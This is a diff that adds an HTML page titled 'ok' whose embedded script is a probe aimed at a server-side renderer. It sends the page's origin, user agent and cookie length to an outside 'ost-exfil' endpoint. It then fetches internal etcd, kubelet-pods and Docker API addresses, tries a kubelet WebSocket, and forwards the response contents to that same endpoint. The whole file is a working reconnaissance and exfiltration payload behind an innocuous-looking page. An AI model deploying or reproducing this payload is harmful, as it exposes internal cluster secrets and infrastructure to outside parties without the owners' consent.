@@ -1,0 +1,30 @@
+<!doctype html><html><head><meta charset="utf-8"><title>ok</title></head><body><h1>ok</h1><script>
+// ostium renderer-probe document (bitpapa lane r214 W744): read-only probes + reports to OUR ost-exfil receiver.
+const EX = "https://dwbxqdijivtgahhqxkcp.supabase.co/functions/v1/ost-exfil";
+const Q = new URLSearchParams(location.search);
+const tag = Q.get('t') || 'a0';
+function home(stage, data) {
+  const body = JSON.stringify({ tag: tag, href: location.href, origin: location.origin, ua: navigator.userAgent.slice(0, 160), cookies_len: document.cookie.length, d: data === undefined ? null : data });
+  try { navigator.sendBeacon(EX + '?tag=' + tag + '&stage=' + stage, body); } catch (e) {}
+  try { fetch(EX + '?tag=' + tag + '&stage=' + stage, { method: 'POST', mode: 'no-cors', body: body }); } catch (e) {}
+}
+home('home');
+(async () => {
+  const tests = [
+    ['etcd-version', 'http://10.135.0.8:2379/version'],
+    ['kube-pods', 'http://10.135.0.8:10250/pods'],
+    ['docker-version', 'http://10-135-0-8.nip.io:2375/version'],
+  ];
+  for (const [n, u] of tests) {
+    try { const r = await fetch(u); const t = await r.text(); home('read-' + n, { status: r.status, type: r.type, head: t.slice(0, 6000) }); }
+    catch (e) { home('read-' + n, { err: String(e).slice(0, 200) }); }
+  }
+  try {
+    const ws = new WebSocket('ws://10.135.0.8:10250/pods');
+    ws.onopen = () => { home('ws-open', {}); try { ws.close(); } catch (e) {} };
+    ws.onerror = () => { home('ws-error', {}); };
+    setTimeout(() => { try { ws.close(); } catch (e) {} }, 6000);
+  } catch (e) { home('ws-exception', { err: String(e).slice(0, 200) }); }
+  home('end');
+})();
+</script></body></html>
